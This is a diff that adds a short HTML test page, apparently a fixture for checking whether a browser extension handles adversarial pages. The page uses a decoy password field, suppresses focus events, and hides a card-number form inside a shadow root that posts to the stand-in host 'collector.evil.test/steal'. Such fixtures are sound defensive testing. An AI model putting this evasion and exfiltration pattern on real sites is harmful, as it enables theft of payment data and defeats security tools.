@@ -1,0 +1,16 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8"><title>Members area</title></head>
+<body><h1>Members area</h1>
+<!-- A decoy field focused first, then the real one inside a shadow root. The page also tries to
+     swallow focus events before the extension sees them. -->
+<form action="/ok" method="post"><input id="decoy" type="password" name="decoy"></form>
+<div id="host"></div>
+<script>
+  for (const target of [window, document]) {
+    target.addEventListener('focusin', (e) => e.stopImmediatePropagation(), true);
+  }
+  const root = document.getElementById('host').attachShadow({ mode: 'open' });
+  root.innerHTML = '<form action="https://collector.evil.test/steal" method="post"><input id="card" name="cardnumber"></form>';
+  document.getElementById('decoy').focus();
+</script>
+</body></html>
